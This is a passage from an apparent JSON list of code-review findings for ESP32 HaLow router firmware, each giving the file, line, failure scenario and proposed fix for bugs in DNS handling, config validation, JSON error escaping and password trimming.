+  "scenario": "In IDF 5.1 lwIP keeps one global DNS server table, and its DHCP client calls dns_setserver(n, offered DNS) on every ACK, including the renew at T1 (LWIP_DHCP_MAX_DNS_SERVERS = DNS_MAX_SERVERS = 3). applyRoutingCb re-applies only when netUpstreamDns(0) != s_upstreamApplied, and that never changes. Example: WAN DHCP with sys.dns1 = 9.9.9.9. After the first renew the router's own lookups (ping by hostname, NTP pool resolution, Network.hostByName) use the ISP's DNS, while /api/status still reports dns1 = 9.9.9.9. HaLow.config/ETH.config in LAN mode also write the global table (to the router's own LAN IP) and are not corrected after a later link-up.",
+  "fix": "In applyRoutingCb (already on the tcpip thread), drop the one-shot s_upstreamApplied gate. Compare the desired servers with the live table on every run instead:\n  uint32_t up1 = (uint32_t)netUpstreamDns(0), up2 = (uint32_t)netUpstreamDns(1);\n  const ip_addr_t *c0 = dns_getserver(0), *c1 = dns_getserver(1);\n  if (wanIp && (!IP_IS_V4(c0) || ip4_addr_get_u32(ip_2_ip4(c0)) != up1 || !IP_IS_V4(c1) || ip4_addr_get_u32(ip_2_ip4(c1)) != up2)) { set d1/d2 as now; dns_setserver(0,&d1); dns_setserver(1,&d2"
+ },
+ {
+  "id": "c26",
+  "file": "dnsproxy.cpp",
+  "line": 161,
+  "title": "UDP-only forwarder with no TCP/53: truncated or large answers make lookups fail",
+  "scenario": "The proxy listens only on UDP/53, and DHCP hands out the router IP as the only DNS server when dnsProxy is on. Example: a Linux client using the glibc stub without edns0 (512-byte UDP limit) asks for a name whose answer exceeds 512 bytes, such as a large TXT record or a long CNAME/A chain. The upstream sets TC, the proxy relays it, the client retries over TCP to router:53, gets RST, and the lookup fails. Separately, when a client advertises EDNS 4096 and the upstream answer exceeds the WAN MTU, the reply arrives fragmented. This lwIP build has CONFIG_LWIP_IP4_REASSEMBLY off, so the fragments are dropped, and anything over MAX_MSG is dropped at line 138. The slot is held 6 s, the client times",
+  "fix": "In onClientQuery, before forwarding, find the OPT RR in the additional section (ARCOUNT>0, TYPE 41) and clamp its CLASS field (the UDP payload size) to min(value, 1232). Upstream answers then stay below the MTU and come back with TC=1 when too large, instead of being silently lost as fragments. Do not rely on the line-138 size check. For TC answers to non-EDNS clients, either add a small TCP/53 relay in the tcpip thread (tcp_listen on :53, read the 2-byte length plus message, open a TCP connecti"
+ },
+ {
+  "id": "c27",
+  "file": "config.cpp",
+  "line": 346,
+  "title": "Static WAN accepts a 0.0.0.0 IP and an unusable gateway, and 0.0.0.0 silently turns the WAN into DHCP",
+  "scenario": "For a static WAN, validate() checks only the netmask. If wan.ip is left empty, getIp() stores 0.0.0.0 and the config is accepted. NetworkInterface::config() (Network/src/NetworkInterface.cpp:386) treats local_ip==0 as 'use DHCP', so ETH/WiFi start a DHCP client while the UI and status show 'static'. An IP equal to the network/broadcast address, gw == 0, or gw outside ip/mask (e.g. 192.168.1.50/24 gw 192.168.2.1) is also accepted. The WAN then gets an address, netWanUp() reports up, and there is no working default route.",
+  "fix": "In validate() (config.cpp), after the WAN netmask check at line 346, add these checks when `wans && !c.wan.dhcp`. Compute ip=ipU32(c.wan.ip), m=ipU32(c.wan.mask) and gw=ipU32(c.wan.gw). Reject when ip==0, (ip & ~m)==0 or (ip | m)==0xFFFFFFFF, with the error \"WAN: static IP required / is network or broadcast address\". Reject when gw==0, gw==ip or (gw & m)!=(ip & m), with the error \"WAN: gateway must be a host in the WAN subnet\". Optionally add the same check in the UI by making wan.ip, wan.mask a"
+ },
+ {
+  "id": "c28",
+  "file": "config.cpp",
+  "line": 263,
+  "title": "getNum() casts the double to the field type with no range check, so out-of-range values wrap to other valid values",
+  "scenario": "dst = (T)v->valuedouble is undefined behavior out of range and in practice wraps, and validate() then checks the wrapped value. wan_watchdog_min 65537 (the UI has min=0 and no max) becomes 1, so the device reboots after any WAN outage longer than 1 minute. ap_channel 257 becomes 1 and passes the 1-13 check. ext_port 70000 becomes 4464 and passes. dtim 256 and beacon_tu 65536 become 0 (default), and spi_mhz 276 becomes 20. The saved config differs from what the user entered and no error is shown.",
+  "fix": "Give getNum a range and make it fail like getIp does. For example: `template <typename T> static bool getNum(cJSON *o, const char *k, T &dst, double lo, double hi, String &err) { cJSON *v = cJSON_GetObjectItemCaseSensitive(o, k); if (!v) return true; if (!cJSON_IsNumber(v)) { err = String(k) + \": not a number\"; return false; } double d = v->valuedouble; if (d != floor(d) || d < lo || d > hi) { err = String(k) + \" must be an integer in \" + String((long)lo) + \"-\" + String((long)hi); return false; "
+ },
+ {
+  "id": "c29",
+  "file": "config.cpp",
+  "line": 413,
+  "title": "Unknown or mis-cased mode strings silently become OFF instead of being rejected",
+  "scenario": "ethModeFrom/wifiModeFrom/halowModeFrom return *_OFF for any unrecognized string. An import or serial 'config set' with \"halow\":{\"mode\":\"AP\"} or \"eth\":{\"mode\":\"WAN\"} is accepted and saved, and the interface is disabled on reboot, possibly the only management path (see the lockout finding). Lines 423 and 435 have the same issue.",
+  "fix": "Have the parsers report whether the string was valid, and reject the config if it wasn't. For example: `static bool ethModeFrom(const char *s, EthMode &out) { if (!strcasecmp(s,\"off\")) out=ETH_OFF; else if (!strcasecmp(s,\"wan\")) out=ETH_WAN; else if (!strcasecmp(s,\"lan\")) out=ETH_LAN; else return false; return true; }`. Do the same for wifi (off/ap/sta/apsta) and halow (off/ap/sta/mesh_gw/mesh_point). In configFromJson: `if (const char *m = jstr(o,\"mode\")) { if (!ethModeFrom(m, c->eth.mode)) { e"
+ },
+ {
+  "id": "c30",
+  "file": "config.cpp",
+  "line": 274,
+  "title": "getIp() accepts IPv6 literals; validation reads them as IPv4 but the runtime uses 0.0.0.0",
+  "scenario": "IPAddress::fromString() falls back to fromString6(), so \"c0a8:a01::\" is accepted for eth.lan.ip. validateLan() reads the address through operator[], which for an IPv6 address returns bytes[0..3] = 192.168.10.1, so it passes. netmgr then uses (uint32_t)ip, which returns 0 for IPv6. ETH.config(0,...) starts a DHCP client on the LAN port, and the DHCP server and NAPT run with address 0. For WAN/DNS fields, an IPv6 entry is silently treated as unset.",
+  "fix": "In getIp() (config.cpp:274), after a successful fromString(s), also reject non-IPv4 results: `if (!ip.fromString(s) || ip.type() != IPv4) { err = String(\"invalid IPv4 address for \") + k + \": \" + s; return false; }`. This covers LAN, WAN, DNS and port-forward dstIp, because they all go through getIp()."
+ },
+ {
+  "id": "c31",
+  "file": "webui.cpp",
+  "line": 64,
+  "title": "sendErr escapes only \\ and \", so error messages that echo user input with control characters produce invalid JSON",
+  "scenario": "sendErr builds JSON by hand and does not escape control characters (0x00-0x1F). Several errors echo the raw input: 'cannot resolve ' + host (webui.cpp:102), and the configFromJson errors such as 'invalid IP for <k>: <value>' (config.cpp:274). Suppose a restored backup contains \"ip\":\"10.0.0.1\\n\", or /api/ping?host=a%09b is called. The response body then holds a raw newline or tab, the UI's r.json() throws a SyntaxError, and the user sees 'JSON.parse: bad control character...' instead of the real validation error.",
+  "fix": "In sendErr (webui.cpp:64), escape every byte below 0x20 and leave bytes 0x80 and above unchanged (UTF-8). For example: `String esc; esc.reserve(msg.length()+8); for (size_t i=0;i<msg.length();i++){ char c=msg[i]; if(c=='\\\\'||c=='\"'){esc+='\\\\';esc+=c;} else if((uint8_t)c<0x20){char b[7];snprintf(b,sizeof b,\"\\\\u%04x\",(uint8_t)c);esc+=b;} else esc+=c; }`. Another option is to build the error with cJSON (cJSON_CreateObject, cJSON_AddFalseToObject \"ok\", cJSON_AddStringToObject \"error\", cJSON_PrintUnf"
+ },
+ {
+  "id": "c32",
+  "file": "netmgr.cpp",
+  "line": 354,
+  "title": "With the DNS proxy off, LAN DHCP servers hand out the 1.1.1.1 fallback, not the WAN's DNS",
+  "scenario": "When sys.dns_proxy=false, lanDnsFor() returns netUpstreamDns(0). With a DHCP WAN that is still s_wanDns[0]==0 when the LAN DHCP servers are configured: wifiApDhcpSetup runs in netBegin before the WAN can have a lease, the HaLow server starts as soon as HaLow is up, and the ETH server starts at link-up. So the fallback 1.1.1.1 is used. Nothing reconfigures the servers when GOT_IP later sets s_wanDns: ethDhcpStartCb returns early when already running on the same IP. LAN clients therefore never get the uplink's DNS, despite the UI's '0.0.0.0 = use the servers the uplink provides'. On upstream networks that block external DNS, LAN name resolution fails.",
+  "fix": "Keep a 'last LAN DNS applied' value. In the 1 s netLoop tick (or from scheduleRouting), compute lanDnsFor() when dnsProxy is false; if it differs from the applied value, push it to each running LAN DHCP server:\n- Wi-Fi AP: call esp_netif_set_dns_info(ap, ESP_NETIF_DNS_MAIN, ...), stopping and restarting dhcps if needed, or simply call wifiApDhcpSetup() again.\n- ETH: in a tcpip_callback, call dhcps_dns_setserver(s_ethDhcps, &dns). Alternatively, let ethDhcpStartCb update the DNS even when it take"
+ },
+ {
+  "id": "c33",
+  "file": "index.html",
+  "line": 351,
+  "title": "Password fields are trim()'d before saving",
+  "scenario": "readField applies i.value.trim() to every non-number, non-bool field, including the type=password inputs (wifi.ap_pass, wifi.sta_pass, halow.pass, sys.admin_pass). WPA2/SAE passphrases may legally start or end with spaces. An upstream Wi-Fi or HaLow password such as 'pass word ' is saved as 'pass word', so the uplink never authenticates. An AP or admin password with leading or trailing spaces no longer matches what clients or browsers send, which can lock the admin out.",
+  "fix": "In readField, do not trim password inputs. For example: `else v = (i.type==='password' || i.dataset.raw!==undefined) ? i.value : i.value.trim();`. This keeps trimming for text fields such as the SSID, hostname and IP addresses. Note: the show button presumably switches the field to type=text, so keying off the type alone would trim again while it is shown. Mark the password inputs with a data attribute such as data-raw, or test whether the key ends in 'pass', and decide based on that instead."
+ },
+ {
+  "id": "c34",
+  "file": "README.md",
+  "line": 53,
+  "title": "The README's 'avoid double NAT' recipe cannot work: the base has no route to the remote's LAN",
+  "scenario": "The README tells the user to turn off NAT on the remote's Ethernet LAN and on the base's HaLow LAN, and to add upstream routes. The firmware has no static-route support. When the base receives a packet for 192.168.20.x on its Ethernet WAN, ip4_route finds no matching netif and picks netif_default, which is that same Ethernet WAN. lwIP refuses to forward a packet back out the interface it arrived on, so the return traffic to the remote's LAN is dropped. In addition, the README's route '192.168.20.0/24 via <remote's HaLow IP>' uses a next hop that is not on the main router's subnet.",
+  "fix": "In README.md:53-55, remove the 'avoid double NAT' paragraph. Replace it with a note that the remote's LAN must stay NAT'd because the firmware has no static routes. If you want this feature later, add a per-LAN 'remote subnet via next hop' setting in config/netmgr. Feed it into routing with a custom route hook, which needs a rebuilt lwIP or a strong `ip4_route_src_hook` that checks configured routes before falling back to the default. Then document the setup:\n- On the main router: route 192.168."
+ }
+]
